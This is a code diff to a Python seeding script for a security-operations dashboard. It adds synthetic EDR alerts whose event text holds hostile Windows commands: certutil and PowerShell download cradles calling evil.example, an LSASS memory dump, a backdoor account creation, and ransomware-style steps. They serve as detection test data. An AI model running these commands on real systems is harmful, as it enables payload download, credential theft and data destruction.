@@ -25,10 +25,12 @@ from secops_api.response import reactive as r
 TID = UUID("11111111-1111-1111-1111-111111111111")
 eng = create_engine(os.environ["SECOPS_DATABASE_URL"])
 g = InMemoryGraph()
-import_cmdb(g, str(TID), Path(os.environ["SECOPS_CMDB_CSV"]).read_text())
+cmdb = Path(os.environ["SECOPS_CMDB_CSV"]).read_text()
+import_cmdb(g, str(TID), cmdb)
 with tenant_session(TID, eng) as s:
     load(s, TID)
-edr = FakeEdr({h: {} for h in ("web-1", "app-1", "dc-1")})
+HeuristicBackend.PRICE = dict.fromkeys(HeuristicBackend.PRICE, 0.0)  # no model ran, so no cost
+edr = FakeEdr({ln.split(",")[0]: {} for ln in cmdb.splitlines()[1:] if ln})
 svc = r.Services(
     eng,
     LLMGateway(HeuristicBackend()),
@@ -41,16 +43,18 @@ svc = r.Services(
 )
 
 
-def alert(i: str, host: str, cmd: str, title: str, sev: int = 3) -> dict[str, Any]:
+def alert(
+    i: str, host: str, cmd: str, title: str, sev: int = 3, user: str = "jdoe"
+) -> dict[str, Any]:
     return {
         "id": i,
         "title": title,
         "host": host,
-        "user": "jdoe",
+        "user": user,
         "severity": sev,
         "signal_quality": 0.9,
         "tool": "edr",
-        "events": [{"id": f"{i}-1", "text": cmd}],
+        "events": [{"id": f"{i}-{n}", "text": c} for n, c in enumerate(cmd.split(" && "), 1)],
     }
 
 
@@ -78,4 +82,59 @@ r.run_incident(
     alert("a4", "web-1", "C:\\Veeam\\backup-agent.exe --job nightly", "Backup agent activity", 1),
     {},
 )
+# More synthetic incidents so the dashboard shows a realistic mix. Verdicts and actions come from
+# the pipeline, not from this file.
+for a in [
+    alert(
+        "a5",
+        "fin-ws-12",
+        "certutil -urlcache -split -f http://evil.example/p.exe p.exe && "
+        "powershell IEX (New-Object Net.WebClient).DownloadString('http://evil.example/s')",
+        "Payload download via certutil on fin-ws-12",
+        3,
+        "mlee",
+    ),
+    alert(
+        "a6",
+        "hr-ws-04",
+        "net user svc_sync Winter2026 /add",
+        "Unexpected local account created on hr-ws-04",
+        2,
+        "rpatel",
+    ),
+    alert(
+        "a7",
+        "mail-1",
+        "rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 624 C:\\temp\\l.dmp full",
+        "LSASS memory dump on mail-1",
+        4,
+        "svc_exchange",
+    ),
+    alert(
+        "a8",
+        "vpn-gw",
+        "nltest /dclist:corp && whoami /all",
+        "Domain discovery from vpn-gw",
+        2,
+        "contractor7",
+    ),
+    alert(
+        "a9",
+        "hr-ws-04",
+        "bcdedit /set {default} recoveryenabled no && rename Q4-payroll.xlsx Q4-payroll.xlsx.locked",
+        "Ransomware precursor on hr-ws-04",
+        4,
+        "rpatel",
+    ),
+    alert(
+        "a10",
+        "web-1",
+        "wuauclt.exe windows update patch-window KB5034441",
+        "Scheduled patching on web-1",
+        1,
+        "SYSTEM",
+    ),
+    alert("a11", "app-1", "ccmexec.exe sccm client inventory cycle", "SCCM inventory scan", 1),
+]:
+    r.run_incident(svc, TID, a, iocs if a["severity"] > 1 else {})
 print("seeded")
